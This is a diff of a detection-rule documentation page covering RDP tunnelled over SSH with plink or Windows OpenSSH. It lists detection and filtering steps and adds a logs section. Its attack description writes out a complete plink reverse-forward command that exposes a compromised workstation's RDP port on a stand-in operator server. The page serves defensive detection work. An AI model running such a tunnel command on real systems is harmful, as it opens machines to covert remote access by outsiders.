@@ -11,6 +11,10 @@ attack: ["T1572", "T1021.001"]
 > 2. Add a process rule for `plink` and `ssh` with a remote forward to port 3389 or a reverse SOCKS forward, matching plink by `OriginalFileName`.
 > 3. Exclude servers where admins tunnel RDP through a local OpenSSH server in a [filter file](/docs/filtering), by host and account.
 
+## Logs to collect
+
+<LogsToCollect />
+
 ## The attack
 
 A compromised workstation behind NAT can't accept an inbound RDP connection from the internet, so the operator makes the workstation dial out instead. `plink.exe -ssh -P 443 -R 13389:127.0.0.1:3389 tunnel@203.0.113.10` opens an SSH session to their server and publishes the workstation's RDP port there. They then connect their RDP client to `127.0.0.1:13389` on their own server. The session arrives on the workstation from the far end of the tunnel, which is the workstation itself. Windows OpenSSH does the same with `ssh.exe -R`, and since Windows 10 1809 that binary is signed by Microsoft and already installed.
